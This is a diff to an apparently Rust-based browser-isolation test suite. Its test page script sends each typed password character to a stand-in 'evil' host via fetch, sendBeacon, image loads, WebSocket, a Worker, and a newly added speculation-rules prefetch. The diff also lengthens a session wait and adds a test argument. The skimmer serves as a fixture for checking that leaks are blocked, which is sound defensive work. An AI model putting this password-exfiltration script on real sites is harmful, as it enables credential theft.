@@ -219,6 +219,9 @@ fn site(r: &Req, log: &Seen, evil: &str) -> Resp {
              document.forms[0].pass.oninput = e => {{ const v = x(e.target.value), u = '{evil}/spy/' + v;
                fetch(u, {{mode: 'no-cors'}}).catch(() => 0); navigator.sendBeacon(u, v); new Image().src = u;
                try {{ new WebSocket(u.replace('http', 'ws')) }} catch {{}}
+               const s = document.createElement('script'); s.type = 'speculationrules';
+               s.textContent = JSON.stringify({{prefetch: [{{urls: [u], eagerness: 'immediate'}}], prerender: [{{urls: ['/plain/' + v], eagerness: 'immediate'}}]}});
+               document.head.append(s);
                new Worker(URL.createObjectURL(new Blob([`fetch('${{u}}', {{mode: 'no-cors'}})`])));
              }}</script>",
             form("action=/plain method=post", FIELDS)
@@ -303,7 +306,7 @@ impl World {
     }
     /// Waits until the agent's browser has a session with this cookie.
     async fn wait_for_session(&self, cookie: &str) {
-        for _ in 0..200 {
+        for _ in 0..600 {
             for c in self.agent.contexts().await {
                 if self.agent.cookies(Some(&c)).await == [cookie] {
                     return;
@@ -612,6 +615,7 @@ async fn the_private_browser_has_a_bare_environment_and_no_side_ways() {
         &rules,
         common::MASTER,
         &program,
+        40,
     )
     .await;
     let r = w.login(&mut s, &format!("/side?{port}")).await;
